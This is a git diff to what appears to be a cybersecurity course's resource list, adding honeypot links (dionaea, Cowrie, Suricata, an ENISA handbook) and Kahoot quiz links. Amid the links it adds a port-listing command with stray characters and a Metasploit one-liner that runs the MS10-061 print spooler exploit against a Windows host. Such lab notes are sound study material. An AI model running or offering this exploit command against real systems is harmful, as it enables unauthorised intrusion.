@@ -24,6 +24,18 @@ Windows 10 ova
 * [YARA - The pattern matching swiss knife for malware researchers (virustotal.github.io)](https://virustotal.github.io/yara/)
 * [cloudsecuritylabs/Phishing.Database (github.com)](https://github.com/cloudsecuritylabs/Phishing.Database)
 
+# HoneyPots
+* [Introduction — dionaea 0.11.0 documentation](https://dionaea.readthedocs.io/en/latest/introduction.html#how-it-works)
+* [Features - Suricata](https://suricata.io/features/)
+* [PowerPoint Presentation (hhs.gov)](https://www.hhs.gov/sites/default/files/using-honeypots-network-intrusion-detection.pdf)
+* [Cowrie Honeypot on Ubuntu (formerly Kippo) | HackerTarget.com](https://hackertarget.com/cowrie-honeypot-ubuntu/)
+* [Setting up dionaea & cowrie with mhn](https://neil-fox.github.io/Setting-up-Dionaea-&-Cowrie-with-MHN/)
+* [Honeypots CERT Exercise Handbook (europa.eu)](https://www.enisa.europa.eu/topics/trainings-for-cybersecurity-specialists/online-training-material/documents/Honeypots_CERT_Exercise_Handbook.pdf)
+* [How to setup malware honeypot (V2) | Sample Collection • Adlice Software](https://www.adlice.com/catch-malware-with-your-own-honeypot-v2/)
+
+sudo lsof -i -P -n | grep LISTENooo]u7                        
+msfconsole -x "use exploit/windows/smb/ms10_061_spoolss; set PNAME XPSPrinter; set RHOST ; set LHOST ; set LPORT 4444; exploit; exit"
+
 # Kahoots
 - 1. Endpoint https://kahoot.it/challenge/?quiz-id=7e1ae79b-0fe7-4b3f-9006-c7f97e04b828&single-player=true
 - 2. Honeypot - https://kahoot.it/challenge/?quiz-id=1068ab51-9a3a-41de-b7c9-2c0add15d0d9&single-player=true
